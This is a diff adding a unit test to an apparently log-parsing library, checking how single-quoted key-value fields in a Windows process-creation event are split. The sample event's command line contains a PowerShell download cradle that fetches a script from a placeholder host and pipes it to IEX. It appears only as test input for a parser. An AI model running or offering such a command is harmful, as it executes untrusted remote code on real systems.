@@ -79,6 +79,28 @@ class FormatTest(unittest.TestCase):
         p.add({"_raw": raw})
         self.assertEqual(p.events, 1)
 
+    def test_single_quoted_kv_with_embedded_quotes(self):
+        """Flattened Windows KV events wrap multi-word values in single quotes,
+        often containing double-quoted paths or single-quoted PowerShell strings."""
+        raw = (
+            "EventID=4688 Computer=ws01.corp.example SubjectUserName=jdoe SubjectLogonId=0x1a2b "
+            "NewProcessName='C:\\Program Files\\PowerShell\\7\\pwsh.exe' "
+            "CommandLine='\"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -NoProfile "
+            "-Command \"(New-Object Net.WebClient).DownloadString('https://cdn.example.com/a.ps1') | IEX\"' "
+            "TargetUserSid='S-1-5-18 SID' ParentProcessName='C:\\Windows\\System32\\cmd.exe'"
+        )
+        self.assertEqual(detect_format(raw), "kv")
+        got = dict(fields(raw, "kv"))
+        self.assertEqual(got["NewProcessName"], r"C:\Program Files\PowerShell\7\pwsh.exe")
+        self.assertIn("DownloadString('https://cdn.example.com/a.ps1') | IEX", got["CommandLine"])
+        self.assertEqual(got["TargetUserSid"], "S-1-5-18 SID")
+        self.assertEqual(got["ParentProcessName"], r"C:\Windows\System32\cmd.exe")
+        self.assertEqual(shape._parse_state(raw, "kv"), "whole")
+
+        # Empty single-quoted value and unclosed single quote safety fallback
+        self.assertEqual(dict(fields("a='' b='two words'", "kv")), {"a": "", "b": "two words"})
+        self.assertEqual(dict(fields("a='unclosed b=ok", "kv"))["b"], "ok")
+
 
 class ProfileTest(unittest.TestCase):
     def test_profile(self):
